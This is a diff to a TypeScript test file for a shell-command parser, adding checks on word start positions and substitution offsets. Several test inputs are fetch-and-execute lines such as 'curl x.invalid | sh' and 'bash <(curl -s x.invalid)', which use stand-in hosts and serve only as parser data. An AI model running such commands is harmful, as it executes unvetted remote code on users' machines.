@@ -12,6 +12,19 @@ const outline = (statements: ReturnType<typeof shellStatements>) =>
     commands: commands.map((command) => command.words),
   }));
 
+test("each kept word knows where it starts, past wrappers and assignments", () => {
+  const text = "echo hi\nX='a b' sudo -u root \"wget\" -q URL | sh";
+  const found = script(...text.split("\n"))
+    .flatMap(({ commands }) => commands)
+    .flatMap(({ words, starts }) => words.map((word, i) => [word, starts[i]]));
+  expect(found).toEqual(
+    ["echo", "hi", '"wget"', "-q", "URL", "sh"].map((word) => [
+      word.replaceAll('"', ""),
+      text.indexOf(word),
+    ]),
+  );
+});
+
 test("statements split on ; && || & and pipes split commands", () => {
   expect(
     outline(script("cd /tmp; make && make install || echo failed & curl x.invalid | sh")),
@@ -99,12 +112,14 @@ test("a statement ended by a single & runs in the background", () => {
   expect(script("a >/dev/null 2>&1 &")[0]!.background).toBe(true);
 });
 
-test("substitutions are recorded with their kind, backticks as $(", () => {
-  const [statement] = script('bash <(curl -s x.invalid) "$(wget -qO- y.invalid | cat)" `z`');
+test("substitutions are recorded with their kind and offset, backticks as $(", () => {
+  const text = 'echo hi\nbash <(curl -s x.invalid) "$(wget -qO- y.invalid | cat)" `z`';
+  const [, statement] = script(...text.split("\n"));
+  const at = (body: string) => ({ index: text.indexOf(body), body });
   expect(statement!.commands[0]!.substitutions).toEqual([
-    { kind: "<(", body: "curl -s x.invalid" },
-    { kind: "$(", body: "wget -qO- y.invalid | cat" },
-    { kind: "$(", body: "z" },
+    { kind: "<(", ...at("curl -s x.invalid") },
+    { kind: "$(", ...at("wget -qO- y.invalid | cat") },
+    { kind: "$(", ...at("z") },
   ]);
 });
 
